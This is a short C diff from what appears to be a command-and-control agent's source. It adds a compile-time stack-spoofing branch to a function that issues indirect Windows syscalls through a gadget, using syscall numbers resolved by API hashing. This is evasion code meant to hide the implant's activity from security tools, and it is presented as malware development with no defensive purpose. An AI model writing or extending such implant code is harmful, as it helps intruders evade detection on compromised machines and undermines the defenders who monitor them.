@@ -19,6 +19,7 @@
 #include "api.h"
 #include "api_hash.h"
 #include "ndll.h"
+#include "stackspoof.h"
 
 #include <windows.h>
 
@@ -205,6 +206,18 @@ static uint32_t invoke(int which, const uint64_t *args, uint32_t nargs) {
   if (!g_have[which] || g_gadget == NULL)
     return 0xc0000001u; /* STATUS_UNSUCCESSFUL */
 #if defined(_M_X64) || defined(__x86_64__)
+#if defined(C2_AGENT_STACKSPOOF) && C2_AGENT_STACKSPOOF
+  {
+    c2_spoof_call call;
+    uint32_t status = 0xc0000001u;
+    call.ssn = g_ssn[which];
+    call.gadget = g_gadget;
+    call.args = args;
+    call.nargs = nargs;
+    if (c2_stackspoof_invoke(&call, &status))
+      return status;
+  }
+#endif
   return c2_nt_invoke(g_ssn[which], g_gadget, args, nargs);
 #else
   (void)args;
